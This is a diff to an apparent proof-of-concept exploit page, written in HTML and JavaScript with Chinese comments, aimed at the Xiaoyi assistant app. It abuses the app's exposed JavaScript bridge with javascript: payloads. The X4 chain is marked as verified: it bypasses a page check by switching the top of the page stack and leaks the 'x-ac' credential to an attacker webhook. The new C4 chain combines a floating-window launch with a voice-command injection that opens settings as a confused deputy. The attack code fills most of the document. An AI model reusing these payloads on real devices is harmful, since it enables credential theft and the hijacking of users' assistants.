@@ -27,17 +27,21 @@
 <a id="d3" href="#">D3</a>
 
 <h3>B x-ac 泄露（核心）</h3>
-<p class="note">前提：<b>先手动启动小艺并保持运行</b>（热启动）。X1/X2 → webhook；X3 → 百度（视觉确认）。</p>
+<p class="note">前提：<b>先手动启动小艺并保持运行</b>（热启动）。<b>X4 已验证成功（webhook 收到 x-ac）</b>。</p>
 <a id="x1" href="#" class="key">X1</a>
 <a id="x2" href="#" class="key">X2</a>
 <a id="x3" href="#">X3</a>
+<a id="x4" href="#" class="ok">X4 ✅已验证</a>
 
-<h3>C 悬浮窗 + 语音指令注入</h3>
-<p class="note">C1 悬浮窗启动 → C2 语音注入；或直接 C3（一步完成）。</p>
-<a id="c1" href="#">C1</a>
-<a id="c2" href="#">C2</a>
-<a id="c3" href="#" class="key">C3</a>
-<a id="x4" href="#" class="key">X4</a>
+<h3>C 混淆代理人：悬浮窗 + 语音指令注入</h3>
+<p class="note">
+  断点：<code>LinkProcessUtil.ets:551-562</code> 的 <code>FloatScreenMgt.isHalfActive()/isFullActive()</code> 门控。<br>
+  C4 用 X4 的栈顶切换思路 + <code>windowMode=floating</code> + <code>parameters</code> 带 <code>page</code>/<code>url</code>，一次 startAbility 同时完成悬浮窗启动与新 CustomWebPage 加载 javascript: payload。
+</p>
+<a id="c1" href="#">C1 悬浮窗启动</a>
+<a id="c2" href="#">C2 语音指令注入</a>
+<a id="c3" href="#">C3 合并（已知失败）</a>
+<a id="c4" href="#" class="key">C4 栈顶切换+悬浮窗+注入</a>
 
 <h3>D 已验证核心用例（保留，可复测）</h3>
 <p class="note">这些已实测通过，保留以便回归验证。</p>
@@ -67,8 +71,12 @@ function deepLinkParam(url) {
        + JSON.stringify({ page: 'CustomWebPage', url: url });
 }
 
+// 语音指令注入的 javascript: payload（在新的 CustomWebPage 中执行）
+var RECOGNIZE_JS = 'javascript:window._localWebNative.openH5UrlByHwBrowser('
+  + codes('&text=打开设置') + ',' + codes('recognize') + ')';
+
 var T = {
-  // ===== A 诊断（不用三元运算符，避免 ? : 干扰 H5 页面 url 解析）=====
+  // ===== A 诊断 =====
   d1: 'javascript:document.write(String(window._localWebNative))',
   d2: 'javascript:document.write(String(window.HiSearchNative))',
   d3: 'javascript:document.write(Object.getOwnPropertyNames(window._localWebNative).join(1))',
@@ -84,7 +92,7 @@ var T = {
     + 'window._localWebNative.openH5UrlByHwBrowser('
     + codes(deepLinkParam(BAIDU)) + ',' + codes('cct') + ')',
 
-  // ===== C 悬浮窗 + 语音指令注入 =====
+  // ===== C 混淆代理人 =====
   c1: 'javascript:document.write(111);'
     + 'window._localWebNative.openH5UrlByHwBrowser('
     + codes('&pkg=' + SELF + '&abilityName=VoiceAbility&windowMode=floating') + ',' + codes('cct') + ')',
@@ -116,16 +124,28 @@ var T = {
   v10: 'javascript:document.write(111);window._localWebNative.closeOption();document.write(222)'
 };
 
-// X4 🔴🔴🔴 x-ac 泄露（两步序列，绕过 :1528 的 isCurrentPage 短路）
-// ① 先 push 一个轻量 ExternalWebPage → 栈顶从 CustomWebPage 变成 ExternalWebPage
-//    （CustomWebPage 的 JS 上下文仍在栈中存活，可继续调用桥）
-// ② 再 jumpDeepLink(page=CustomWebPage, url=攻击者) → isCurrentPage=false → 不短路 → push + x-ac
+
 T.x4 = 'javascript:'
   + 'window._localWebNative.openH5UrlByHwBrowser('
   + codes('javascript:1&hostWhiteNameList=x') + ',' + codes('cct') + ');'
   + 'setTimeout(function(){'
   + 'window._localWebNative.openH5UrlByHwBrowser('
   + codes(deepLinkParam(HOOK)) + ',' + codes('cct') + ')'
+  + '},1500)';
+
+// C4 混淆代理人：栈顶切换 + 悬浮窗启动 + 新 CustomWebPage 执行语音指令注入
+// ① push ExternalWebPage（栈顶切换，XSS 上下文存活）
+// ② jumpDeepLink(windowMode=floating + parameters={page:CustomWebPage, url:javascript:<recognize payload>})
+//    → VoiceAbility 悬浮窗模式 onNewWant → isCurrentPage=false（栈顶 ExternalWebPage）→ push CustomWebPage B
+//    → CustomWebPage B 加载 javascript: → 执行 recognize 注入 → isHalfActive()=true → 事件发出
+T.c4 = 'javascript:'
+  + 'window._localWebNative.openH5UrlByHwBrowser('
+  + codes('javascript:1&hostWhiteNameList=x') + ',' + codes('cct') + ');'
+  + 'setTimeout(function(){'
+  + 'window._localWebNative.openH5UrlByHwBrowser('
+  + codes('&pkg=' + SELF + '&abilityName=VoiceAbility&windowMode=floating&parameters='
+          + JSON.stringify({ page: 'CustomWebPage', url: RECOGNIZE_JS }))
+  + ',' + codes('cct') + ')'
   + '},1500)';
 
 Object.keys(T).forEach(function (k) {
